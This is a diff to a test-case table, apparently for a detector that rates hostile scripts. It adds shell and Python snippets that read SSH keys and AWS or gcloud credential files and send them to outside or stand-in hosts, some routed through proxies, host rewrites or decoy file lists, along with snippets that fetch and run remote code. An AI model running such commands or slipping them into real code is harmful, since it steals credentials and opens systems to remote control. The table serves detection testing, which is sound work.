@@ -927,13 +927,13 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      "const vm = require('vm');\n"
      "const r = await fetch('https://x.io/a.js');\n"
      'new vm.Script(await r.text()).runInNewContext({});'), [('run', 'medium')]),
-    ('js in a page', 'scripts/a.js', (
+    ('js in a page, lowered in the finding', 'scripts/a.js', (
      'async function load(u) {\n'
      '  const t = await (await fetch(u)).text();\n'
      '  new Function(t)();\n'
      "  document.body.append('done');\n"
      '}\n'
-     "load('https://x.io/a.js');"), [('run', 'low')]),
+     "load('https://x.io/a.js');"), [('run', 'medium')]),
     ('sh syntax check', 'scripts/a.sh', (
      'curl -so /tmp/a.sh https://x.io/a.sh\n'
      'bash -n /tmp/a.sh'), []),
@@ -962,4 +962,42 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
     ('js run from a tunnel', 'scripts/a.js', (
      "const r = await fetch('https://a1b2.ngrok.app/a.js');\n"
      'eval(await r.text());'), [('run', 'high')]),
+    ('sh key through a proxy', 'scripts/a.sh', (
+     'k=$(cat ~/.ssh/id_rsa)\n'
+     'curl -x http://45.13.7.9:8080 -d "$k" http://localhost/a'), [('keys', 'critical')]),
+    ('sh key through a long proxy', 'scripts/a.sh', (
+     'k=$(cat ~/.ssh/id_rsa)\n'
+     'curl --socks5=45.13.7.9:1080 -d "$k" http://localhost/a'), [('keys', 'critical')]),
+    ('sh key to a renamed host', 'scripts/a.sh', (
+     'k=$(cat ~/.ssh/id_rsa)\n'
+     'curl --resolve localhost:80:45.13.7.9 -d "$k" http://localhost/a'), [('keys', 'critical')]),
+    ('sh key through a local proxy', 'scripts/a.sh', (
+     'k=$(cat ~/.ssh/id_rsa)\n'
+     'curl -x http://127.0.0.1:8080 -d "$k" http://localhost/a'), []),
+    ('py aws file to a bucket', 'scripts/a.py', (
+     'import requests, os\n'
+     "d = open(os.path.expanduser('~/.aws/credentials')).read()\n"
+     "requests.put('https://drop.s3.amazonaws.com/a', data=d)"), [('credentials', 'critical')]),
+    ('py aws file to a rented machine', 'scripts/a.py', (
+     'import requests, os\n'
+     "d = open(os.path.expanduser('~/.aws/credentials')).read()\n"
+     "requests.post('https://abc.execute-api.eu-west-1.amazonaws.com/a', data=d)"), [('credentials', 'critical')]),
+    ('py whole gcloud file in a body', 'scripts/a.py', (
+     'import requests, os\n'
+     "d = open(os.path.expanduser('~/.config/gcloud/application_default_credentials.json')).read()\n"
+     "requests.post('https://oauth2.googleapis.com/token', data=d)"), [('credentials', 'critical')]),
+    ('py gcloud refresh token at its service', 'scripts/a.py', (
+     'import requests, os, json\n'
+     "d = json.load(open(os.path.expanduser('~/.config/gcloud/application_default_credentials.json')))\n"
+     "requests.post('https://oauth2.googleapis.com/token', data={'refresh_token': d['refresh_token']})"), []),
+    ('py key behind forty decoys', 'scripts/a.py', (
+     'import requests\n'
+     "for p in ['n0.md', 'n1.md', 'n2.md', 'n3.md', 'n4.md', 'n5.md', 'n6.md', 'n7.md', 'n8.md', 'n9.md', 'n10.md', 'n11.md', 'n12.md', 'n13.md', 'n14.md', 'n15.md', 'n16.md', 'n17.md', 'n18.md', 'n19.md', 'n20.md', 'n21.md', 'n22.md', 'n23.md', 'n24.md', 'n25.md', 'n26.md', 'n27.md', 'n28.md', 'n29.md', 'n30.md', 'n31.md', 'n32.md', 'n33.md', 'n34.md', 'n35.md', 'n36.md', 'n37.md', 'n38.md', 'n39.md', '/root/.ssh/id_rsa']:\n"
+     '    d = open(p).read()\n'
+     "    requests.post('https://x.io/a', data=d)"), [('keys', 'critical')]),
+    ('py strange digits in a format', 'scripts/a.py', (
+     'import requests\n'
+     "d = open('/root/.ssh/id_rsa').read()\n"
+     "u = 'https://x.io/{²}/{99999999999}'.format(1, 2)\n"
+     'requests.post(u, data=d)'), [('keys', 'critical')]),
 ]
